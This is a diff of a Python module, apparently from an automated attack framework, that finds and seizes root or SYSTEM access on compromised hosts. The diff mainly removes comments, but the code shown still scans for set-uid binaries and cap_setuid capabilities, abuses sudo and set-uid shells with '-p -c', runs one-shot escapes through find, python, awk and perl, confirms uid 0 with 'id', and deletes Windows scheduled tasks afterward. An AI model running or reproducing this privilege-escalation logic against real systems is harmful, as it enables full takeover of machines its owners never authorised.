@@ -1,5 +1,3 @@
-"""escalate — discover HOW root/SYSTEM is reachable on a box, then take it over."""
-
 import json
 import re
 import shlex
@@ -15,13 +13,10 @@ FAMILIES = ("sudo", "sudo_pw", "suid", "capexec")
 HINT_ORDERS = {
     "sudo": ("sudo", "sudo_pw", "suid", "capexec"),
     "sudo_pw": ("sudo_pw", "sudo", "suid", "capexec"),
-    # nakon's `capexec:pending-discovery` covers the suid-* families too
     "escape": ("suid", "capexec", "sudo", "sudo_pw"),
     "capexec": ("suid", "capexec", "sudo", "sudo_pw"),
 }
 
-# ONE shell token: root_cmd appends it to the label's prefix, and `bash -p -c id`
-# / `python3 -c id` only behave with a bare word; `id` reports the effective uid.
 PROOF_CMD = "id"
 UID0_RE = re.compile(r"(?:^|\s)e?uid=0(?:\(|\s|$)")
 
@@ -30,17 +25,13 @@ SUID_SCAN = "find / -xdev -perm -4000 -type f 2>/dev/null | head -40"
 CAP_SCAN = ("command -v getcap >/dev/null 2>&1 && getcap -r / 2>/dev/null "
             "| grep -i cap_setuid | head -10")
 
-# binaries usable as a command PREFIX (`<prefix> <cmd>`, what root_cmd needs)
 SHELL_SUFFIX = {"bash": "-p -c", "sh": "-p -c", "dash": "-p -c", "ksh": "-p -c",
                 "zsh": "-p -c", "env": "/bin/sh -p -c"}
 SHELL_ORDER = ("bash", "sh", "dash", "ksh", "zsh", "env")
 
-# escapes that embed the command in their own argument: usable one-shot,
-# never as a routing label
 ONE_SHOT = ("find", "python3", "python2", "python", "awk", "gawk", "mawk", "nawk",
             "perl")
 
-# a box with no root path never acquires one from us: stop burning discovery calls
 FAILURE_LIMIT = 3
 
 
@@ -139,7 +130,6 @@ class Escalate(Effect):
         except GuardrailError:
             raise
         except AssertionError:
-            # winexec's quoting invariant: a bug in OUR command shape, not a box failure
             raise
         except Exception as exc:
             notes.append(f"transport error on {short(cmd, 60)!r}: "
@@ -147,8 +137,6 @@ class Escalate(Effect):
             return None
 
     def _prove(self, ctx, ip, fh, label, notes, timeout=45):
-        """Run the label's OWN root_cmd wrapper for `id`: byte-for-byte what every
-        later root command will produce. This is the whole point of the effect."""
         cmd = root_cmd(PROOF_CMD, labelled(fh, label))
         safe = redact(cmd, fh.get("password"))
         res = self._ssh(ctx, ip, fh, cmd, notes, timeout=timeout)
@@ -161,8 +149,6 @@ class Escalate(Effect):
         return False, safe, f"rc={rc} {short(err or out)}"
 
     def _withdraw(self, ctx, ip, fh, label, notes):
-        """A stale label is a string predicate that keeps routing broken wrappers;
-        withdrawing it turns silent corruption into a loud rejection."""
         ctx.world.add_foothold(ip, fh.get("user"), fh.get("password") or "", "user",
                                windows=bool(fh.get("windows")),
                                key_path=fh.get("key_path"), escalation="")
@@ -264,8 +250,6 @@ class Escalate(Effect):
             return None, None, "suid: no set-uid binary found"
         notes.append(f"set-uid binaries on {ip}: {short(', '.join(paths), 300)}")
 
-        # shell clone is a command prefix (routable); one-shot escapes cannot be
-        # re-run by the router, so they are never labelled
         shells = sorted((p for p in paths if basename(p) in SHELL_SUFFIX),
                         key=lambda p: (SHELL_ORDER.index(basename(p)), p))
         for path in shells:
@@ -285,14 +269,12 @@ class Escalate(Effect):
         return None, None, "suid: no usable set-uid escape"
 
     def _note_other_escapes(self, paths, notes):
-        """Binaries NOT taken over are evidence, not silence."""
         others = [p for p in paths if basename(p) in ONE_SHOT]
         if others:
             notes.append("also present (one-shot escapes, not routable — improvise "
                          "can use them): " + short(", ".join(sorted(others)), 200))
 
     def _one_shot_root(self, ctx, ip, fh, paths, notes):
-        """Prove (never label) escapes that embed the command in their argument."""
         for path in sorted(p for p in paths if basename(p) in ONE_SHOT):
             cmd = one_shot_cmd(path, PROOF_CMD)
             if cmd is None:
@@ -397,8 +379,7 @@ class Escalate(Effect):
 
     def _windows_restore(self, task, out_file):
         return {"recipe": [
-            # idempotent: both are already gone; recorded so the organizer's table
-            # is complete and a re-run can't leave the one-shot task behind
+            # idempotent: both are already gone; recorded so the organizer's table is complete and a re-run can't leave the one-shot task behind
             f"schtasks /Delete /TN '{task}' /F",
             f"Remove-Item -Path '{out_file}' -ErrorAction SilentlyContinue",
         ], "secrets": None}
